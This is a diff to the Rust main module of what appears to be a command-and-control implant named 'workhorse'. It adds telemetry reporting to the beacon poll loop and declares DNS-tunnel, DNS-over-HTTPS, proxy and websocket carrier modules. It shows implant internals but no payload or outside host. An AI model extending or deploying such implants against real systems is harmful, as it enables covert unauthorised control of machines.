@@ -1,11 +1,20 @@
 mod capability;
+mod carrier;
 mod client;
 mod config;
+mod dnstunnel;
+mod dohwire;
+mod hbpolicy;
 mod noise;
 mod pb;
+mod proxy;
 mod runtime;
+mod ratelimit;
 mod serverkey;
+mod telemetry;
+mod tls;
 mod wire;
+mod ws;
 
 #[cfg(test)]
 mod tests;
@@ -14,13 +23,14 @@ mod embedded {
     include!(concat!(env!("OUT_DIR"), "/embedded_config.rs"));
 }
 
-use std::time::Duration;
+use std::time::{Duration, Instant};
 
 use prost::Message;
 
 use crate::client::{Client, ClientError};
 use crate::config::ImplantConfig;
 use crate::runtime::{AcceptOutcome, TaskRuntime};
+use crate::telemetry::{build_telemetry_frame, TelemetrySnapshot, TELEMETRY_INTERVAL_SECS};
 
 pub fn agent_version() -> String {
     let base = "workhorse/0.1.0-m5";
@@ -103,6 +113,7 @@ fn handle_frame(
             Some(pb::control_message::Body::TrafficPolicy(tp)) => {
                 client.blob_kbps = tp.blob_kbps;
                 client.tasks_per_min = tp.tasks_per_min;
+                rt.set_tasks_per_min(tp.tasks_per_min);
                 eprintln!("traffic policy applied blob_kbps={} tasks_per_min={}", client.blob_kbps, client.tasks_per_min);
             }
             Some(pb::control_message::Body::CancelTask(cancel)) => {
@@ -150,6 +161,9 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
     let (mut rt, mut result_rx, notify) = TaskRuntime::new(cfg.max_concurrent_tasks as usize);
     let mut pending_results: Vec<pb::TaskResult> = Vec::new();
     let mut pending_controls: Vec<pb::ControlMessage> = Vec::new();
+    let stats_start = Instant::now();
+    let mut poll_count: u64 = 0;
+    let mut next_telemetry_at: Option<Instant> = None;
     let mut backoff = Duration::from_secs(1);
     let max_backoff = Duration::from_secs(15);
     loop {
@@ -203,7 +217,35 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                 }
             }
         }
-        let bundle = match client.build_poll_bundle(&pending_results, &pending_controls) {
+        let telemetry_due = next_telemetry_at
+            .map(|t| Instant::now() >= t)
+            .unwrap_or(true);
+        let mut extra_frames: Vec<pb::Frame> = Vec::new();
+        if telemetry_due {
+            let (running, queued) = rt.snapshot();
+            let (completed, failed) = rt.task_counts();
+            let snap = TelemetrySnapshot {
+                uptime_sec: stats_start.elapsed().as_secs() as i64,
+                sleep_sec: client.sleep_sec,
+                jitter_pct: client.jitter_pct,
+                key_epoch: client.epoch,
+                poll_count,
+                tasks_completed: completed,
+                tasks_failed: failed,
+                tasks_running: running,
+                tasks_queued: queued,
+                blob_pending: false,
+                pivots_active: 0,
+                traffic_blob_kbps: if client.blob_kbps > 0 { Some(client.blob_kbps) } else { None },
+                traffic_tasks_per_min: if client.tasks_per_min > 0 { Some(client.tasks_per_min) } else { None },
+                interactive_boost: rt.interactive_boosted(),
+            };
+            match build_telemetry_frame(&snap) {
+                Ok(tf) => extra_frames.push(tf),
+                Err(e) => eprintln!("telemetry frame encode failed: {e}"),
+            }
+        }
+        let bundle = match client.build_poll_bundle(&pending_results, &pending_controls, &extra_frames) {
             Ok(b) => b,
             Err(e) => {
                 eprintln!("build poll bundle failed: {e}");
@@ -215,6 +257,10 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
             Ok(resp) => {
                 pending_results.clear();
                 pending_controls.clear();
+                poll_count += 1;
+                if telemetry_due {
+                    next_telemetry_at = Some(Instant::now() + Duration::from_secs(TELEMETRY_INTERVAL_SECS));
+                }
                 for frame in resp.frames {
                     handle_frame(&mut client, &mut rt, frame, &mut pending_results, &mut pending_controls);
                 }
